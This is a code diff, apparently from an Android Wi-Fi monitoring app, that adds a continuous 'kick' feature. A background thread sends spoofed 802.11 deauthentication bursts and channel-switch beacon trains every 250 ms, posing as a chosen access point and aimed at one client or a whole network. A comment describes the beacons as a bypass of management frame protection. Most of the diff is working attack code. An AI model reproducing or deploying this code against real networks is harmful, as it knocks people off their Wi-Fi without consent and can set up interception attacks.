@@ -37,6 +37,7 @@
 #include "logger.h"
 #include "RadiotapBuilder.h"
 #include "TxMode.h"
+#include "KickFrames.h"
 #include "sta/Dot11.h"
 
 namespace {
@@ -112,6 +113,25 @@ IRadio *g_radio = nullptr;  // set while a capture runs; kick() refuses before t
 std::mutex g_kick_mu;
 uint16_t g_kick_seq = 0;
 std::vector<uint8_t> g_rt_24, g_rt_5;  // NOACK radiotap: 1M CCK / 6M OFDM
+// ⚡ Continuous kick (docs/net-ops-threats.md): kickStart spawns a thread
+// (kickLoop below) that sends a deauth burst and/or a CSA beacon train every
+// 250 ms until kickStop()/a restart, or the capture ends — runProbe's
+// teardown joins it before the radio dies, the same lifetime handshake as
+// the one-shot kick. g_kick_channel is the hop loop's hold: the target
+// AP's announced channel while a kick runs, 0 = none (keep hopping).
+// g_kick_loop_frames is the loop's own frame count (besides KICK_FRAMES):
+// only kickStop() zeroes it — the teardown just traces it — so a stop
+// requested after the capture ended still returns the true total.
+std::atomic<int> g_kick_channel{0};
+std::atomic<bool> g_kick_active{false};
+std::atomic<int> g_kick_loop_frames{0};
+std::thread g_kick_thread;
+// Serializes spawn/join of g_kick_thread between kickStart, kickStop and
+// the capture teardown: concurrent calls would otherwise race on the
+// std::thread object itself. The loop thread never takes this mutex, and
+// g_kick_mu is never held across a join — the loop thread may be waiting
+// for g_kick_mu mid-tick, and joining it while holding it would deadlock.
+std::mutex g_kick_thread_mu;
 
 void put32(FILE *f, uint32_t v) { std::fwrite(&v, sizeof v, 1, f); }
 
@@ -736,6 +756,85 @@ void resetStats() {
     std::fill(g_per_channel.begin(), g_per_channel.end(), 0);
 }
 
+// One frame out through the claimed handle: radiotap + body. The caller
+// holds g_kick_mu and has checked g_tx_armed/g_radio (kick()'s lifetime
+// handshake — the radio is only reset under the same mutex).
+bool kickSend(const uint8_t *body, size_t n, const std::vector<uint8_t> &rt) {
+    std::vector<uint8_t> pkt;
+    pkt.reserve(rt.size() + n);
+    pkt.insert(pkt.end(), rt.begin(), rt.end());
+    pkt.insert(pkt.end(), body, body + n);
+    return g_radio->send_packet(pkt.data(), pkt.size());
+}
+
+// The continuous kick's send loop (see the globals above): every 250 ms a
+// deauth burst (4 frames, reason 7, the one-shot kick's builder) and/or a
+// 5-beacon CSA train with switch count 5→1, until kickStop()/a restart or
+// the capture ends. Each tick takes g_kick_mu ALONE and re-checks
+// TX-armed under it, so a tick that starts after the radio died sends
+// nothing; the mutex is not held across ticks, so teardown never waits a
+// whole kick. When the loop holds a channel, a tick sends only once the hop
+// thread has actually retuned there — a tick racing the retune would air
+// frames on the previous hop channel. Unheld (unknown AP channel, deauth
+// only) it hops along: the sustained version of the one-shot kick.
+void kickLoop(const uint8_t *ap, const uint8_t *client, int mode, int annCh, int newCh,
+              const std::string &ssid) {
+    const bool wantDeauth = mode != 1;  // 0 = deauth, 2 = both
+    const bool wantCsa = mode != 0;      // 1 = CSA, 2 = both
+    while (g_kick_active.load() && !g_stop.load() && g_running.load()) {
+        int sent = 0;
+        {
+            std::lock_guard<std::mutex> kl(g_kick_mu);
+            if (g_tx_armed.load() && g_radio) {
+                const int hold = g_kick_channel.load();
+                const int cur = static_cast<int>(g_stats[CURRENT_CHANNEL].load());
+                if (hold == 0 || cur == hold) {
+                    const std::vector<uint8_t> &rt = (cur >= 1 && cur <= 14) ? g_rt_24 : g_rt_5;
+                    if (wantDeauth) {
+                        for (int i = 0; i < 4; i++) {
+                            std::vector<uint8_t> f =
+                                devourer::sta::mgmt_hdr(devourer::sta::kFcDeauth, client, ap, ap);
+                            devourer::sta::put_le16(f, 7);
+                            devourer::sta::assign_seq(f, g_kick_seq++);
+                            if (!kickSend(f.data(), f.size(), rt)) break;  // adapter gone; next tick re-checks
+                            sent++;
+                        }
+                    }
+                    if (wantCsa) {
+                        // AngryOxide PMF bypass: beacons are broadcast and
+                        // carry no MME, so clients cannot filter them.
+                        for (int count = 5; count >= 1; count--) {
+                            std::vector<uint8_t> f =
+                                whyfi::buildCsaBeacon(ap, ssid, annCh, newCh, count);
+                            if (f.empty()) break;  // SSID refused — skip the beacon
+                            devourer::sta::assign_seq(f, g_kick_seq++);
+                            if (!kickSend(f.data(), f.size(), rt)) break;
+                            sent++;
+                        }
+                    }
+                }
+            }
+        }
+        if (sent > 0) {
+            g_kick_loop_frames += sent;
+            g_stats[KICK_FRAMES] += sent;
+        }
+        std::this_thread::sleep_for(std::chrono::milliseconds(250));
+    }
+}
+
+// Stop the running kick loop (if any): clear the flag, join the thread,
+// drop the channel hold. Caller holds g_kick_thread_mu (see its comment).
+// Returns whether a loop was actually running; the frame counter is left
+// alone — each caller decides (kickStop exchanges it, the teardown only
+// traces it, kickStart restarts from zero).
+bool stopKickLoopLocked() {
+    const bool wasActive = g_kick_active.exchange(false) || g_kick_thread.joinable();
+    if (g_kick_thread.joinable()) g_kick_thread.join();
+    g_kick_channel = 0;
+    return wasActive;
+}
+
 std::string jstr(JNIEnv *env, jstring s) {
     const char *c = env->GetStringUTFChars(s, nullptr);
     std::string out(c ? c : "");
@@ -864,14 +963,29 @@ std::string runProbe(int fd, const std::string &lockDir, const std::vector<int> 
             continue;
         }
         if (g_hunt_path.load() >= 0) setPath(-1);
+        // Kick: hold the target AP's channel while a continuous kick runs
+        // (kickStart set g_kick_channel) — the same shape as the hunt lock
+        // above, and after it, so a hunt wins if both are ever set (the UI
+        // layer prevents that; native is belt-and-braces).
+        const int kickCh = g_kick_channel.load();
+        if (kickCh > 0) {
+            if (g_stats[CURRENT_CHANNEL] != kickCh) {
+                trace("kick: staying on channel " + std::to_string(kickCh));
+                radio->FastRetune(static_cast<uint8_t>(kickCh), true);
+                g_stats[CURRENT_CHANNEL] = kickCh;
+            }
+            std::this_thread::sleep_for(std::chrono::milliseconds(50));
+            continue;
+        }
         const int ch = channels[i++ % channels.size()];
         if (i > 1 || g_stats[CURRENT_CHANNEL] != ch) {
             radio->FastRetune(static_cast<uint8_t>(ch), true);
             g_stats[CURRENT_CHANNEL] = ch;
         }
         if (i <= channels.size()) trace("first visit to channel " + std::to_string(ch));
-        // In short steps, so a hunt's channel lock applies at once.
-        for (int slept = 0; slept < dwellMs && !g_stop && g_hunt_channel.load() == 0; slept += 50)
+        // In short steps, so a hunt's or a kick's channel lock applies at once.
+        for (int slept = 0; slept < dwellMs && !g_stop && g_hunt_channel.load() == 0 &&
+                                g_kick_channel.load() == 0; slept += 50)
             std::this_thread::sleep_for(std::chrono::milliseconds(std::min(50, dwellMs - slept)));
     }
 
@@ -890,6 +1004,16 @@ std::string runProbe(int fd, const std::string &lockDir, const std::vector<int> 
     g_rx_chains = -1;
     g_path_switchable = false;
     trace("stopping RX");
+    // Continuous kick: end the loop thread before the radio dies, so the
+    // g_kick_mu handshake below finds no kick in flight across
+    // StopRxLoop/join/reset. The frame count is traced here but NOT
+    // zeroed — only kickStop() exchanges it, so a stop requested after the
+    // capture ended still returns the true total to the service's log.
+    {
+        std::lock_guard<std::mutex> tl(g_kick_thread_mu);
+        if (stopKickLoopLocked())
+            trace("kick aborted: " + std::to_string(g_kick_loop_frames.load()) + " frames");
+    }
     // Kick's lifetime handshake (see kick()): the same mutex covers its
     // armed-check and send loop, so holding it here means no kick can be
     // in flight across StopRxLoop/join/reset. onFrame never takes it, so
@@ -1103,6 +1227,88 @@ Java_com_whyfi_app_usbmon_UsbMonitorNative_kick(JNIEnv *env, jobject, jstring ap
         trace("kick: " + std::to_string(sent) + " " + (disassoc == JNI_TRUE ? "disassoc" : "deauth") +
               " from " + apS + " to " + (clS.empty() ? "the whole BSS" : clS) + " on channel " + std::to_string(ch));
     return sent;
+}
+
+// ⚡ Continuous kick: deauth bursts and/or a CSA beacon train every 250 ms
+// "from" apMac to clientMac (empty = the whole BSS), until kickStop(), a
+// new kickStart, or the capture ends. mode is MonitorKickMode.native
+// (0 deauth, 1 CSA, 2 both; anything else falls back to deauth, the same
+// stale-pairing guard as the Kotlin side's fromNative). Returns the channel
+// the hop loop holds for the kick (the AP's announced channel, ≥ 1), 0
+// when it runs unheld (unknown channel, deauth only), or negative on
+// refusal: -1 no capture / TX never armed / a bad MAC, -2 CSA mode with
+// no usable announced channel.
+extern "C" JNIEXPORT jint JNICALL
+Java_com_whyfi_app_usbmon_UsbMonitorNative_kickStart(JNIEnv *env, jobject, jstring apStr, jstring clientStr,
+                                                     jint mode) {
+    const std::string apS = jstr(env, apStr), clS = jstr(env, clientStr);
+    if (!g_running.load() || !g_tx_armed.load()) return -1;
+    uint8_t ap[6], client[6];
+    unsigned v[6];
+    // The six-specifier form, like setHunt: one %x per MAC octet, so the
+    // == 6 check can actually pass (a dropped specifier always fails it).
+    if (apS.size() < 17 || std::sscanf(apS.c_str(), "%x:%x:%x:%x:%x:%x", &v[0], &v[1], &v[2], &v[3], &v[4], &v[5]) != 6)
+        return -1;
+    for (int i = 0; i < 6; i++) ap[i] = static_cast<uint8_t>(v[i]);
+    if (clS.size() >= 17 && std::sscanf(clS.c_str(), "%x:%x:%x:%x:%x:%x", &v[0], &v[1], &v[2], &v[3], &v[4], &v[5]) == 6)
+        for (int i = 0; i < 6; i++) client[i] = static_cast<uint8_t>(v[i]);
+    else
+        for (int i = 0; i < 6; i++) client[i] = 0xff;  // whole BSS
+    if (mode != 0 && mode != 1 && mode != 2) mode = 0;
+    // The AP's facts for the hold and the beacon body — copied out under the
+    // map's lock; never read under g_sets_mu while sending.
+    int annCh = 0, newCh = 0;
+    std::string ssid;
+    {
+        std::lock_guard<std::mutex> lock(g_sets_mu);
+        auto it = g_devices.find(key(ap));
+        if (it != g_devices.end()) { annCh = it->second.annCh; ssid = it->second.ssid; }
+    }
+    // CSA gate (the ruling): refuse when the AP's channel is unknown or has
+    // no valid adjacent channel — buildCsaBeacon does not range-gate its
+    // inputs, this is the gate. Refused before stopping a running kick, so
+    // a refused start leaves the old one alive.
+    if (mode != 0) {
+        if (annCh == 0) return -2;
+        newCh = whyfi::csaAdjacentChannel(annCh);
+        if (newCh == 0) return -2;
+    }
+    // One active kick: stop any running loop (the same procedure as
+    // kickStop) and start ours under one hold of the lifecycle mutex, so a
+    // concurrent stop cannot land between the two.
+    {
+        std::lock_guard<std::mutex> tl(g_kick_thread_mu);
+        stopKickLoopLocked();
+        g_kick_loop_frames = 0;  // fresh count, like kickStop's exchange
+        g_kick_channel = annCh;
+        g_kick_active = true;
+        // The lambda copies the MAC arrays (a std::thread ctor would decay
+        // them to pointers into this frame).
+        g_kick_thread = std::thread([ap, client, mode, annCh, newCh, ssid] {
+            kickLoop(ap, client, mode, annCh, newCh, ssid);
+        });
+    }
+    trace("kick: continuous " + std::string(mode == 1 ? "CSA" : mode == 2 ? "both" : "deauth") +
+          " from " + apS + " to " + (clS.empty() ? "the whole BSS" : clS) +
+          (annCh > 0 ? " on channel " + std::to_string(annCh) : " (channel unknown, hopping)"));
+    return annCh;
+}
+
+// ⚡ Stop the running continuous kick (if any) and return the frames it
+// sent — the loop's own count in addition to the KICK_FRAMES stat, also
+// when called after the capture ended (only this exchange zeroes it); 0
+// when none was running.
+extern "C" JNIEXPORT jint JNICALL
+Java_com_whyfi_app_usbmon_UsbMonitorNative_kickStop(JNIEnv *, jobject) {
+    bool wasActive;
+    int frames;
+    {
+        std::lock_guard<std::mutex> tl(g_kick_thread_mu);
+        wasActive = stopKickLoopLocked();
+        frames = g_kick_loop_frames.exchange(0);
+    }
+    if (wasActive) trace("kick: stopped after " + std::to_string(frames) + " frames");
+    return frames;
 }
 
 // Hunt target as "aa:bb:cc:dd:ee:ff" (empty ends the hunt) and the channel
